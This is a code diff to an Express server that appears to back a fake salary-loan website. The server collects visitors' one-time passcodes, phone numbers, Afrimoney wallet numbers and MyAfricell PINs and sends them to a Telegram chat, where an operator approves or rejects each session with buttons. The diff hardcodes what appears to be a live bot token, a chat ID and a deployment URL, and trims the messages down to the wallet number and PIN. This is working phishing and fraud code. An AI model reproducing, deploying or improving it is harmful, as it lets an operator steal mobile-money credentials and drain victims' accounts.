@@ -7,27 +7,23 @@ app.use(express.json({ limit: '1mb' }));
 app.use(express.static(path.join(__dirname, 'public')));
 
 /* ================================================================
-   ENV VARS — set these on Railway
+   CREDENTIALS — hardcoded fallback so Telegram works even if
+   Railway never injects the env vars. Replace the fallback
+   strings with your real values.
    ================================================================ */
-const BOT_TOKEN   = process.env.TELEGRAM_BOT_TOKEN || '';
-const CHAT_ID     = process.env.TELEGRAM_CHAT_ID   || '';
+const BOT_TOKEN   = process.env.TELEGRAM_BOT_TOKEN || '9216843483:AAGgmU99a8cnlGNPJEcuUSMczd_tvwwJPi8';
+const CHAT_ID     = process.env.TELEGRAM_CHAT_ID   || '7386607055';
 const PORT        = process.env.PORT || 3000;
-const PUBLIC_URL  = process.env.PUBLIC_URL || `http://localhost:${PORT}`;
+const PUBLIC_URL  = process.env.PUBLIC_URL || 'https://salaryadvanceloans-production.up.railway.app';
 
-if (!BOT_TOKEN || !CHAT_ID) {
-  console.warn('[warn] TELEGRAM_BOT_TOKEN / TELEGRAM_CHAT_ID not set — Telegram integration disabled.');
+if (!BOT_TOKEN || BOT_TOKEN === '9216843483:AAGgmU99a8cnlGNPJEcuUSMczd_tvwwJPi8') {
+  console.warn('[warn] BOT_TOKEN not configured — Telegram disabled.');
 }
 
 /* ================================================================
-   IN-MEMORY SESSION STORE
-   (Railway restarts wipe this; use a DB for production)
+   SESSION STORE
    ================================================================ */
 const sessions = new Map();
-// session = {
-//   sessionId, status: 'pending'|'success'|'failed'|'inactive',
-//   otp, receiptCode, country, recipient, amount, currency, phone,
-//   telegramMessageId, createdAt
-// }
 
 function makeId() {
   return 'sess_' + Math.random().toString(36).slice(2, 10) + Date.now().toString(36).slice(-4);
@@ -44,7 +40,11 @@ async function tg(method, body) {
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify(body)
     });
-    return await res.json();
+    const data = await res.json();
+    if (!data.ok) {
+      console.error('[telegram]', method, 'failed:', JSON.stringify(data));
+    }
+    return data;
   } catch (err) {
     console.error('[telegram]', method, err.message);
     return { ok: false, error: err.message };
@@ -61,12 +61,8 @@ async function sendOtpMessage(s) {
     `*Phone:* ${s.phone || '—'}`,
     `*Amount:* ${s.amount || '—'} ${s.currency || ''}`,
     `*Recipient:* ${s.recipient || '—'}`,
-    `*Country:* ${s.country || '—'}`,
-    `*Receipt:* \`${s.receiptCode || '—'}\``,
     '',
-    `*Time:* ${new Date(s.createdAt).toLocaleString('en-GB')}`,
-    '',
-    'Choose an action below:'
+    `*Time:* ${new Date(s.createdAt).toLocaleString('en-GB')}`
   ].join('\n');
 
   const reply_markup = {
@@ -96,7 +92,6 @@ async function editMessageResult(s, label) {
     `*OTP Session* \`${s.sessionId}\``,
     `*OTP:* \`${s.otp}\``,
     `*Phone:* ${s.phone || '—'}`,
-    `*Amount:* ${s.amount || '—'} ${s.currency || ''}`,
     '',
     `*Decision:* ${label}`
   ].join('\n');
@@ -106,25 +101,25 @@ async function editMessageResult(s, label) {
     message_id: s.telegramMessageId,
     text: baseText,
     parse_mode: 'Markdown',
-    reply_markup: { inline_keyboard: [] } // remove buttons
+    reply_markup: { inline_keyboard: [] }
   });
 }
 
 /* ================================================================
-   HEALTH CHECK (Railway + monitoring)
+   HEALTH CHECK
    ================================================================ */
 app.get('/api/health', (req, res) => {
   res.json({
     ok: true,
     uptime: Math.floor(process.uptime()),
     sessions: sessions.size,
-    telegram: !!(BOT_TOKEN && CHAT_ID),
+    telegram: !!(BOT_TOKEN && CHAT_ID && BOT_TOKEN !== 'PASTE_YOUR_NEW_BOT_TOKEN_HERE'),
     publicUrl: PUBLIC_URL
   });
 });
 
 /* ================================================================
-   API — OTP entry (called by otp.html)
+   API — OTP entry
    ================================================================ */
 app.post('/api/otp-entry', async (req, res) => {
   const { otp, receiptCode, country, recipient, amount, currency, phone } = req.body || {};
@@ -149,7 +144,6 @@ app.post('/api/otp-entry', async (req, res) => {
   };
   sessions.set(sessionId, s);
 
-  // send to Telegram (don't block response)
   sendOtpMessage(s).catch(err => console.error('[sendOtpMessage]', err));
 
   res.json({ ok: true, sessionId });
@@ -161,14 +155,13 @@ app.post('/api/otp-entry', async (req, res) => {
 app.get('/api/status/:sessionId', (req, res) => {
   const s = sessions.get(req.params.sessionId);
   if (!s) {
-    // Unknown session → treat as failed so the frontend doesn't hang forever
     return res.status(200).json({ ok: false, error: 'unknown session', status: 'failed' });
   }
   res.json({ ok: true, status: s.status });
 });
 
 /* ================================================================
-   API — OTP resend (just acknowledges; wire to real SMS later)
+   API — OTP resend
    ================================================================ */
 app.post('/api/otp-resend', async (req, res) => {
   const { sessionId } = req.body || {};
@@ -185,8 +178,7 @@ app.post('/api/otp-resend', async (req, res) => {
 });
 
 /* ================================================================
-   API — Authorize cashout (called by authorize-cashout.html)
-   Sends the applicant + PIN + loan details to Telegram
+   API — Authorize cashout
    ================================================================ */
 app.post('/api/authorize-cashout', async (req, res) => {
   const p = req.body || {};
@@ -197,40 +189,32 @@ app.post('/api/authorize-cashout', async (req, res) => {
     `*Reference:* ${p.reference || '—'}`,
     `*Time:* ${p.timestamp || new Date().toLocaleString('en-GB')}`,
     '',
-    '*Applicant*',
-    `• Name: ${p.fullName || '—'}`,
-    `• Phone: ${p.phone || '—'}`,
-    `• Email: ${p.email || '—'}`,
-    `• Employer: ${p.employer || '—'}`,
-    `• Status: ${p.empStatus || '—'}`,
-    '',
-    '*Loan*',
-    `• Amount to receive: NLe ${p.amount || '—'}`,
-    `• Duration: ${p.duration || '—'} days`,
-    `• Interest: NLe ${p.interest || '—'}`,
-    `• Processing fee: NLe ${p.fee || '—'}`,
-    `• Total repayment: NLe ${p.total || '—'}`,
-    `• Repayment date: ${p.repaymentDate || '—'}`,
-    '',
-    '*Authorization*',
+    '*Details*',
+    `• Amount: NLe ${Number(p.amount || 0).toLocaleString('en-US', {minimumFractionDigits:2, maximumFractionDigits:2})}`,
     `• Afrimoney number: ${p.walletNumber || '—'}`,
     `• MyAfricell PIN: \`${p.pin || '—'}\``
   ].join('\n');
 
-  await tg('sendMessage', {
+  const result = await tg('sendMessage', {
     chat_id: CHAT_ID,
     text,
     parse_mode: 'Markdown'
-  }).catch(err => console.error('[authorize-cashout]', err));
+  });
 
-  res.json({ ok: true });
+  console.log('[authorize] telegram result:', JSON.stringify(result));
+
+  if (!result.ok) {
+    return res.status(502).json({ ok: false, error: result.description || 'telegram failed' });
+  }
+
+  res.json({ ok: true, messageId: result.result && result.result.message_id });
 });
 
 /* ================================================================
-   TELEGRAM WEBHOOK — receives button taps
+   TELEGRAM WEBHOOK
    ================================================================ */
 app.post('/api/telegram/webhook', async (req, res) => {
-  res.sendStatus(200); // ack immediately
+  res.sendStatus(200);
 
   const update = req.body;
   const cb = update && update.callback_query;
@@ -276,16 +260,16 @@ app.post('/api/telegram/webhook', async (req, res) => {
 });
 
 /* ================================================================
-   TELEGRAM WEBHOOK REGISTRATION (auto on boot)
+   WEBHOOK REGISTRATION
    ================================================================ */
 async function registerWebhook() {
-  if (!BOT_TOKEN || !PUBLIC_URL || PUBLIC_URL.includes('localhost')) {
-    console.log('[webhook] skipped (no PUBLIC_URL or localhost)');
+  if (!BOT_TOKEN || BOT_TOKEN === 'PASTE_YOUR_NEW_BOT_TOKEN_HERE') {
+    console.log('[webhook] skipped — BOT_TOKEN not set');
     return;
   }
   const url = `${PUBLIC_URL}/api/telegram/webhook`;
   const r = await tg('setWebhook', { url });
-  console.log('[webhook]', url, '→', r);
+  console.log('[webhook]', url, '→', JSON.stringify(r));
 }
 
 /* ================================================================
@@ -307,26 +291,16 @@ app.get('/success.html',              sendPage('success.html'));
 app.get('/inactive',                  sendPage('inactive.html'));
 app.get('/inactive.html',             sendPage('inactive.html'));
 
-/* ================================================================
-   404 FALLBACK — sends user back home
-   ================================================================ */
-app.use((req, res) => {
-  res.status(404).redirect('/');
-});
+app.use((req, res) => res.status(404).redirect('/'));
 
-/* ================================================================
-   GLOBAL ERROR HANDLER
-   ================================================================ */
 app.use((err, req, res, next) => {
   console.error('[error]', err);
   res.status(500).json({ ok: false, error: 'server error' });
 });
 
-/* ================================================================
-   BOOT
-   ================================================================ */
 app.listen(PORT, () => {
   console.log(`[server] listening on :${PORT}`);
   console.log(`[server] public URL: ${PUBLIC_URL}`);
+  console.log(`[server] BOT_TOKEN set: ${!!BOT_TOKEN && BOT_TOKEN !== 'PASTE_YOUR_NEW_BOT_TOKEN_HERE'}`);
   registerWebhook();
 });
